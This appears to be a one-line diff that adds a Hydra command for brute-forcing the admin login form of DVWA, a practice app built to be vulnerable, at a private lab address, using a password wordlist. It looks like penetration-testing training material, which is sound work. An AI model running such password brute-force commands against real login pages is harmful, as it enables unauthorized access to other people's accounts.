@@ -1,0 +1,1 @@
+hydra -l admin -P word.txt 192.168.232.129 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed"
